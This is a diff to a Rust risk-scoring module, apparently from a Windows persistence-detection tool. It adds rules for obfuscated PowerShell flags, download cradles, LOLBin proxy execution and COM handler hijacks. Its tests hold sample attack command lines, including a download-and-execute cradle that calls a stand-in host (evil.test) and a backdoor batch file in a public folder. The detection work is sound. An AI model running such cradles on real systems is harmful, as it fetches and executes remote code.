@@ -2,7 +2,9 @@
 //! references for every discovered persistence entry.
 
 use crate::model::{Category, PersistenceEntry, RiskHint, RiskLevel, SignatureStatus};
-use crate::path_util::{file_name_lower, suspicious_path_reason};
+use crate::path_util::{
+    file_name_lower, is_unauthenticode_script_or_exec, suspicious_path_reason, tokenize_args,
+};
 
 /// Evaluates all persistence entries in-place, populating `risk_hints`, `risk_score`,
 /// and `risk_level`.
@@ -131,11 +133,40 @@ fn evaluate_signature_and_file(
                 default_mitre,
             ));
         }
+        SignatureStatus::Error => {
+            *score += 25;
+            let detail = ev
+                .signature
+                .error_detail
+                .as_deref()
+                .unwrap_or("OS, file access, or cryptographic error during verification.");
+            hints.push(RiskHint::new(
+                "SIG_VERIFICATION_ERROR",
+                RiskLevel::Medium,
+                "Authenticode verification failed with error",
+                format!("Unable to verify target signature: {detail}"),
+                default_mitre,
+            ));
+        }
+        SignatureStatus::NotApplicable => {
+            if entry
+                .target_path
+                .as_deref()
+                .is_some_and(is_unauthenticode_script_or_exec)
+            {
+                *score += 25;
+                hints.push(RiskHint::new(
+                    "UNAUTHENTICATED_SCRIPT_TARGET",
+                    RiskLevel::Medium,
+                    "Unverifiable script or legacy executable target",
+                    "Target uses an executable or script format (.bat/.cmd/.hta/.com/.pif) that cannot carry an Authenticode signature.",
+                    default_mitre,
+                ));
+            }
+        }
         SignatureStatus::Valid
         | SignatureStatus::CatalogSigned
-        | SignatureStatus::NotApplicable
-        | SignatureStatus::UnsupportedPlatform
-        | SignatureStatus::Error => {}
+        | SignatureStatus::UnsupportedPlatform => {}
     }
 
     // File age heuristic: brand-new files (<= 7 days) warrant closer review, especially if unsigned.
@@ -156,7 +187,9 @@ fn evaluate_signature_and_file(
                     "Unsigned or untrusted persistence target was created or modified within the last 7 days.",
                     default_mitre,
                 ));
-            } else if !ev.signature.is_microsoft && entry.category != Category::BrowserExtensions {
+            } else if !(ev.signature.status.is_trusted() && ev.signature.is_microsoft)
+                && entry.category != Category::BrowserExtensions
+            {
                 *score += 10;
                 hints.push(RiskHint::new(
                     "RECENT_FILE",
@@ -213,6 +246,140 @@ fn evaluate_path_risk(entry: &PersistenceEntry, hints: &mut Vec<RiskHint>, score
     }
 }
 
+/// Detects obfuscated, hidden-window, execution-policy-bypass, or download-cradle
+/// PowerShell command-line flags using token-aware prefix matching.
+fn has_obfuscated_powershell_flags(lower_cmd: &str) -> bool {
+    if lower_cmd.contains("frombase64string")
+        || lower_cmd.contains("downloadstring")
+        || lower_cmd.contains("downloadfile")
+        || lower_cmd.contains("downloaddata")
+        || lower_cmd.contains("net.webclient")
+        || lower_cmd.contains("invoke-expression")
+        || lower_cmd.contains("invoke-webrequest")
+        || lower_cmd.contains("invoke-restmethod")
+        || lower_cmd.contains("start-bitstransfer")
+        || lower_cmd.contains("iex(")
+        || lower_cmd.contains("|iex")
+    {
+        return true;
+    }
+
+    let tokens: Vec<&str> = lower_cmd
+        .split(|c: char| c.is_whitespace() || matches!(c, ';' | '|' | '(' | ')' | '"' | '\''))
+        .filter(|s| !s.is_empty())
+        .collect();
+    for (idx, &tok) in tokens.iter().enumerate() {
+        if matches!(tok, "iex" | "iwr" | "irm") {
+            return true;
+        }
+
+        if let Some(raw_flag) = tok.strip_prefix('-').or_else(|| tok.strip_prefix('/')) {
+            let (flag, inline_val) = match raw_flag.split_once(':') {
+                Some((f, v)) => (f, Some(v)),
+                None => (raw_flag, None),
+            };
+            // PowerShell `-EncodedCommand` abbreviations: `-e`, `-ec`, `-en`, `-enc`, ...
+            if flag == "e"
+                || flag == "ec"
+                || (flag.len() >= 2 && "encodedcommand".starts_with(flag))
+            {
+                return true;
+            }
+            // PowerShell `-WindowStyle Hidden` / `-w 1` / `-win h` / `-w:hidden`
+            if flag == "w" || (flag.len() >= 2 && "windowstyle".starts_with(flag)) {
+                let next_val = inline_val.or_else(|| tokens.get(idx + 1).copied());
+                if let Some(val) = next_val {
+                    if val == "1" || val.starts_with('h') {
+                        return true;
+                    }
+                }
+            }
+            // PowerShell `-ExecutionPolicy Bypass` / `-ep bypass` / `-ex bypass`
+            if flag == "ep"
+                || flag == "ex"
+                || (flag.len() >= 2 && "executionpolicy".starts_with(flag))
+            {
+                let next_val = inline_val.or_else(|| tokens.get(idx + 1).copied());
+                if let Some(val) = next_val {
+                    if val.starts_with("bypass") || val.starts_with("unrestricted") {
+                        return true;
+                    }
+                }
+            }
+        }
+    }
+    false
+}
+
+/// Checks whether a command interpreter's command string embeds a suspicious staging
+/// directory or remote URL when `evaluate_path_risk` did not already flag `target_path`.
+fn inspect_embedded_command_indicators(
+    entry: &PersistenceEntry,
+    lower_cmd: &str,
+    hints: &mut Vec<RiskHint>,
+    score: &mut u32,
+) {
+    let norm = lower_cmd.replace('/', "\\");
+    let has_suspicious_path_hint = hints.iter().any(|h| h.code == "SUSPICIOUS_PATH");
+
+    if !has_suspicious_path_hint {
+        let high_risk_embed = norm.contains(r"\users\public\")
+            || norm.contains(r"\windows\temp\")
+            || norm.contains(r"\appdata\local\temp\")
+            || norm.contains(r"\temp\")
+            || norm.contains(r"\tmp\")
+            || norm.contains(r"\$recycle.bin\");
+        let med_risk_embed = norm.contains(r"\appdata\roaming\")
+            || norm.contains(r"\appdata\local\")
+            || norm.contains(r"\programdata\")
+                && !norm.contains(r"\programdata\microsoft\windows defender\");
+
+        if high_risk_embed {
+            *score += 40;
+            hints.push(RiskHint::new(
+                "SUSPICIOUS_PATH",
+                RiskLevel::High,
+                "Command references payload in high-risk writable directory",
+                format!(
+                    "Interpreter command line references a temporary or world-writable directory: {}",
+                    entry.command.as_deref().unwrap_or("")
+                ),
+                Some(entry.category.default_mitre()),
+            ));
+        } else if med_risk_embed {
+            *score += 25;
+            hints.push(RiskHint::new(
+                "SUSPICIOUS_PATH",
+                RiskLevel::Medium,
+                "Command references payload in user-writable directory",
+                format!(
+                    "Interpreter command line references an AppData/ProgramData path: {}",
+                    entry.command.as_deref().unwrap_or("")
+                ),
+                Some(entry.category.default_mitre()),
+            ));
+        }
+    }
+
+    if lower_cmd.contains("http://") || lower_cmd.contains("https://") {
+        *score += 40;
+        hints.push(RiskHint::new(
+            "LOLBIN_REMOTE_PAYLOAD",
+            RiskLevel::High,
+            "Command interpreter references a remote URL",
+            "Command line invokes a Windows interpreter or host binary with an HTTP/HTTPS URL payload.",
+            Some("T1105"),
+        ));
+    }
+}
+
+fn is_allowlisted_default_winlogon_vm_applet(entry: &PersistenceEntry) -> bool {
+    entry.category == Category::Winlogon
+        && entry.metadata.get("winlogon_value").map(String::as_str) == Some("VmApplet")
+        && !entry.metadata.contains_key("winlogon_non_default")
+        && !entry.metadata.contains_key("winlogon_hkcu_override")
+}
+
 fn evaluate_command_lolbins(entry: &PersistenceEntry, hints: &mut Vec<RiskHint>, score: &mut u32) {
     let Some(cmd) = entry.command.as_deref() else {
         return;
@@ -226,24 +393,22 @@ fn evaluate_command_lolbins(entry: &PersistenceEntry, hints: &mut Vec<RiskHint>,
         .unwrap_or_default();
 
     // 1. PowerShell with obfuscation / hidden window / download cradle flags
-    if host_exe == "powershell.exe" || host_exe == "pwsh.exe" || lower_cmd.contains("powershell") {
-        let obfuscated = lower_cmd.contains(" -enc ")
-            || lower_cmd.contains(" -encodedcommand ")
-            || lower_cmd.contains("frombase64string")
-            || lower_cmd.contains("downloadstring")
-            || lower_cmd.contains("invoke-expression")
-            || lower_cmd.contains(" iex ")
-            || lower_cmd.contains("iex(")
-            || lower_cmd.contains("-w hidden")
-            || lower_cmd.contains("-windowstyle hidden");
-
-        if obfuscated {
+    let tokens = tokenize_args(&lower_cmd);
+    let invokes_ps = host_exe == "powershell.exe"
+        || host_exe == "pwsh.exe"
+        || lower_cmd.contains("powershell")
+        || tokens.iter().any(|t| {
+            let b = file_name_lower(t);
+            b == "pwsh" || b == "pwsh.exe"
+        });
+    if invokes_ps {
+        if has_obfuscated_powershell_flags(&lower_cmd) {
             *score += 70;
             hints.push(RiskHint::new(
                 "LOLBIN_POWERSHELL_OBFUSCATED",
                 RiskLevel::Critical,
                 "Suspicious PowerShell execution flags",
-                "Command invokes PowerShell with encoded, hidden-window, or download-cradle arguments.",
+                "Command invokes PowerShell with encoded, hidden-window, policy-bypass, or download-cradle arguments.",
                 Some("T1059.001"),
             ));
         } else {
@@ -259,7 +424,11 @@ fn evaluate_command_lolbins(entry: &PersistenceEntry, hints: &mut Vec<RiskHint>,
     }
 
     // 2. High-risk script / proxy execution LOLBins
-    let is_mshta = host_exe == "mshta.exe" || lower_cmd.contains("mshta ");
+    let is_mshta = host_exe == "mshta.exe"
+        || lower_cmd.contains("mshta ")
+        || tokens
+            .iter()
+            .any(|t| matches!(file_name_lower(t).as_str(), "mshta" | "mshta.exe"));
     let is_regsvr_url = (host_exe == "regsvr32.exe" || lower_cmd.contains("regsvr32"))
         && (lower_cmd.contains("http://")
             || lower_cmd.contains("https://")
@@ -268,35 +437,58 @@ fn evaluate_command_lolbins(entry: &PersistenceEntry, hints: &mut Vec<RiskHint>,
         && (lower_cmd.contains("javascript:") || lower_cmd.contains("vbscript:"));
     let is_certutil_dl = lower_cmd.contains("certutil") && lower_cmd.contains("urlcache");
     let is_bitsadmin = lower_cmd.contains("bitsadmin") && lower_cmd.contains("transfer");
+    let is_cmd_download = (host_exe == "cmd.exe"
+        || tokens
+            .iter()
+            .any(|t| matches!(file_name_lower(t).as_str(), "cmd" | "cmd.exe")))
+        && (lower_cmd.contains("http://") || lower_cmd.contains("https://"))
+        && (lower_cmd.contains("curl") || lower_cmd.contains("wget") || lower_cmd.contains("tar "));
 
-    if is_mshta || is_regsvr_url || is_rundll_js || is_certutil_dl || is_bitsadmin {
+    let is_script_host = matches!(
+        host_exe.as_str(),
+        "cmd.exe" | "wscript.exe" | "cscript.exe" | "rundll32.exe" | "mshta.exe"
+    ) || tokens.iter().any(|t| {
+        matches!(
+            file_name_lower(t).as_str(),
+            "cmd" | "cmd.exe" | "wscript" | "wscript.exe" | "cscript" | "cscript.exe"
+        )
+    });
+
+    if is_mshta
+        || is_regsvr_url
+        || is_rundll_js
+        || is_certutil_dl
+        || is_bitsadmin
+        || is_cmd_download
+    {
         *score += 65;
         hints.push(RiskHint::new(
             "LOLBIN_PROXY_EXECUTION",
             RiskLevel::High,
             "High-risk LOLBin proxy or script execution",
-            "Command uses a Living-off-the-Land binary (mshta/regsvr32/rundll32 script/certutil/bitsadmin) commonly abused to evade allowlisting.",
+            "Command uses a Living-off-the-Land binary (mshta/regsvr32/rundll32 script/certutil/bitsadmin/curl download) commonly abused to evade allowlisting.",
             Some("T1218"),
         ));
-    } else if matches!(
-        host_exe.as_str(),
-        "cmd.exe" | "wscript.exe" | "cscript.exe" | "rundll32.exe"
-    ) {
-        let is_ms_trusted = entry
-            .evidence
-            .as_ref()
-            .is_some_and(|e| e.signature.status.is_trusted() && e.signature.is_microsoft)
-            && !entry.metadata.contains_key("host_executable");
-        if !is_ms_trusted {
-            *score += 25;
-            hints.push(RiskHint::new(
-                "LOLBIN_SCRIPT_HOST",
-                RiskLevel::Medium,
-                format!("Script or DLL host execution ({host_exe})"),
-                "Persistence launches through a Windows command, script, or DLL host binary.",
-                Some("T1059"),
-            ));
-        }
+    } else if is_script_host && !is_allowlisted_default_winlogon_vm_applet(entry) {
+        // NEVER exempt cmd.exe, wscript.exe, cscript.exe, mshta.exe, or rundll32.exe
+        // based on the Microsoft signature of the host interpreter itself.
+        let label = if host_exe.is_empty() {
+            "command interpreter".to_string()
+        } else {
+            host_exe.clone()
+        };
+        *score += 25;
+        hints.push(RiskHint::new(
+            "LOLBIN_SCRIPT_HOST",
+            RiskLevel::Medium,
+            format!("Script or DLL host execution ({label})"),
+            "Persistence launches through a Windows command, script, or DLL host binary.",
+            Some("T1059"),
+        ));
+    }
+
+    if (is_script_host || invokes_ps) && !is_allowlisted_default_winlogon_vm_applet(entry) {
+        inspect_embedded_command_indicators(entry, &lower_cmd, hints, score);
     }
 }
 
@@ -398,19 +590,31 @@ fn evaluate_category_rules(entry: &PersistenceEntry, hints: &mut Vec<RiskHint>, 
                 ));
             }
             if entry.metadata.get("action_type").map(String::as_str) == Some("ComHandler") {
-                let ms_author = entry
-                    .metadata
-                    .get("author")
-                    .is_some_and(|a| a.to_ascii_lowercase().contains("microsoft"));
-                if !ms_author {
-                    *score += 30;
+                if entry.metadata.get("com_hkcu_override").map(String::as_str) == Some("true") {
+                    *score += 75;
                     hints.push(RiskHint::new(
-                        "TASK_COM_HANDLER",
-                        RiskLevel::Medium,
-                        "Non-Microsoft COM Handler scheduled task",
-                        "Scheduled task triggers a COM CLSID handler rather than a standard executable; inspect InprocServer32.",
-                        Some("T1053.005"),
+                        "TASK_COM_HKCU_HIJACK",
+                        RiskLevel::Critical,
+                        "Scheduled task COM handler hijacked via HKCU",
+                        "Scheduled task COM CLSID resolves through HKCU\\SOFTWARE\\Classes\\CLSID, overriding system COM registration.",
+                        Some("T1546.015"),
                     ));
+                } else {
+                    // Never trust spoofable XML `<Author>` tags; require verified Microsoft signature
+                    // on the resolved COM InprocServer32/LocalServer32 binary.
+                    let ms_signed = entry.evidence.as_ref().is_some_and(|e| {
+                        e.signature.status.is_trusted() && e.signature.is_microsoft
+                    });
+                    if !ms_signed {
+                        *score += 30;
+                        hints.push(RiskHint::new(
+                            "TASK_COM_HANDLER",
+                            RiskLevel::Medium,
+                            "Unverified or non-Microsoft COM Handler scheduled task",
+                            "Scheduled task triggers a COM CLSID handler whose server binary is unresolved or not validly Microsoft-signed.",
+                            Some("T1053.005"),
+                        ));
+                    }
                 }
             }
         }
@@ -713,5 +917,152 @@ mod tests {
             .risk_hints
             .iter()
             .any(|h| h.code == "EXT_EXCESSIVE_PERMISSIONS"));
+    }
+
+    #[test]
+    fn cmd_exe_and_script_hosts_never_score_clean_even_when_ms_signed() {
+        // Case A: Parsed through command-line parser -> target_path = backdoor.bat, host = cmd.exe
+        let mut parsed_cmd = PersistenceEntry::new(Category::RunKeys, r"HKCU\Run", "Backdoor");
+        parsed_cmd.command = Some(r"cmd.exe /c C:\Users\Public\backdoor.bat".to_string());
+        parsed_cmd.target_path = Some(r"C:\Users\Public\backdoor.bat".to_string());
+        parsed_cmd.metadata.insert(
+            "host_executable".to_string(),
+            r"C:\Windows\System32\cmd.exe".to_string(),
+        );
+        parsed_cmd.evidence = Some(make_evidence(
+            SignatureStatus::NotApplicable,
+            false,
+            Some(30),
+        ));
+        evaluate_entry(&mut parsed_cmd);
+        assert!(parsed_cmd.risk_level >= RiskLevel::High);
+        assert!(parsed_cmd.risk_score >= 65);
+        assert!(parsed_cmd
+            .risk_hints
+            .iter()
+            .any(|h| h.code == "UNAUTHENTICATED_SCRIPT_TARGET"));
+        assert!(parsed_cmd
+            .risk_hints
+            .iter()
+            .any(|h| h.code == "LOLBIN_SCRIPT_HOST"));
+        assert!(parsed_cmd
+            .risk_hints
+            .iter()
+            .any(|h| h.code == "SUSPICIOUS_PATH"));
+
+        // Case B: Unparsed/unresolved target_path = Microsoft-signed cmd.exe directly
+        let mut raw_cmd = PersistenceEntry::new(Category::RunKeys, r"HKCU\Run", "RawCmd");
+        raw_cmd.command = Some(r"cmd.exe /c C:\Users\Public\backdoor.bat".to_string());
+        raw_cmd.target_path = Some(r"C:\Windows\System32\cmd.exe".to_string());
+        raw_cmd.evidence = Some(make_evidence(
+            SignatureStatus::CatalogSigned,
+            true,
+            Some(400),
+        ));
+        evaluate_entry(&mut raw_cmd);
+        assert!(raw_cmd.risk_level >= RiskLevel::High);
+        assert!(raw_cmd.risk_score >= 65);
+        assert!(raw_cmd
+            .risk_hints
+            .iter()
+            .any(|h| h.code == "LOLBIN_SCRIPT_HOST"));
+
+        // Case C: Simple cmd.exe /c whoami with Microsoft-signed cmd.exe must NOT be CLEAN 0
+        let mut simple_cmd = PersistenceEntry::new(Category::RunKeys, r"HKCU\Run", "SimpleCmd");
+        simple_cmd.command = Some("cmd.exe /c whoami".to_string());
+        simple_cmd.target_path = Some(r"C:\Windows\System32\cmd.exe".to_string());
+        simple_cmd.evidence = Some(make_evidence(
+            SignatureStatus::CatalogSigned,
+            true,
+            Some(400),
+        ));
+        evaluate_entry(&mut simple_cmd);
+        assert!(simple_cmd.risk_level >= RiskLevel::Medium);
+        assert!(simple_cmd.risk_score >= 25);
+
+        // Case D: Unresolved wscript.exe with Microsoft-signed host must NOT be CLEAN 0
+        let mut wscript = PersistenceEntry::new(Category::RunKeys, r"HKCU\Run", "WscriptRun");
+        wscript.command = Some("wscript.exe //E:vbscript".to_string());
+        wscript.target_path = Some(r"C:\Windows\System32\wscript.exe".to_string());
+        wscript.evidence = Some(make_evidence(
+            SignatureStatus::CatalogSigned,
+            true,
+            Some(400),
+        ));
+        evaluate_entry(&mut wscript);
+        assert!(wscript.risk_level >= RiskLevel::Medium);
+        assert!(wscript
+            .risk_hints
+            .iter()
+            .any(|h| h.code == "LOLBIN_SCRIPT_HOST"));
+    }
+
+    #[test]
+    fn scores_signature_error_unauthenticated_scripts_and_ps_flag_variants() {
+        let mut err_entry = PersistenceEntry::new(Category::RunKeys, r"HKLM\Run", "LockedBin");
+        err_entry.target_path = Some(r"C:\Program Files\App\locked.exe".to_string());
+        err_entry.evidence = Some(make_evidence(SignatureStatus::Error, false, Some(60)));
+        evaluate_entry(&mut err_entry);
+        assert!(err_entry.risk_level >= RiskLevel::Medium);
+        assert!(err_entry
+            .risk_hints
+            .iter()
+            .any(|h| h.code == "SIG_VERIFICATION_ERROR"));
+
+        // Spoofed <Author>Microsoft</Author> must NOT bypass ComHandler risk.
+        let mut com = PersistenceEntry::new(Category::ScheduledTasks, r"\Custom", "FakeMsCom");
+        com.metadata
+            .insert("action_type".to_string(), "ComHandler".to_string());
+        com.metadata
+            .insert("author".to_string(), "Microsoft Corporation".to_string());
+        evaluate_entry(&mut com);
+        assert!(com.risk_level >= RiskLevel::Medium);
+        assert!(com.risk_hints.iter().any(|h| h.code == "TASK_COM_HANDLER"));
+
+        // HKCU COM hijack must escalate to Critical.
+        let mut com_hijack =
+            PersistenceEntry::new(Category::ScheduledTasks, r"\Microsoft", "HijackedCom");
+        com_hijack
+            .metadata
+            .insert("action_type".to_string(), "ComHandler".to_string());
+        com_hijack
+            .metadata
+            .insert("com_hkcu_override".to_string(), "true".to_string());
+        evaluate_entry(&mut com_hijack);
+        assert_eq!(com_hijack.risk_level, RiskLevel::Critical);
+        assert!(com_hijack
+            .risk_hints
+            .iter()
+            .any(|h| h.code == "TASK_COM_HKCU_HIJACK"));
+
+        // PowerShell obfuscation flag abbreviations & cradles
+        for cmd in [
+            "powershell -e JABhAA==",
+            "powershell -ec JABhAA==",
+            "powershell -en JABhAA==",
+            "powershell -w 1 -f script.ps1",
+            "powershell -win h script.ps1",
+            "pwsh -ep bypass -File run.ps1",
+            "powershell -c \"iwr https://evil.test/a.ps1 | iex\"",
+            "powershell -c \"irm https://evil.test/a\"",
+            "powershell -c \"(New-Object Net.WebClient).DownloadFile('https://x','a')\"",
+        ] {
+            let mut ps = PersistenceEntry::new(Category::RunKeys, r"HKCU\Run", "PsTest");
+            ps.command = Some(cmd.to_string());
+            ps.target_path =
+                Some(r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe".to_string());
+            evaluate_entry(&mut ps);
+            assert_eq!(
+                ps.risk_level,
+                RiskLevel::Critical,
+                "PowerShell command should score Critical: {cmd}"
+            );
+            assert!(
+                ps.risk_hints
+                    .iter()
+                    .any(|h| h.code == "LOLBIN_POWERSHELL_OBFUSCATED"),
+                "Missing LOLBIN_POWERSHELL_OBFUSCATED for: {cmd}"
+            );
+        }
     }
 }
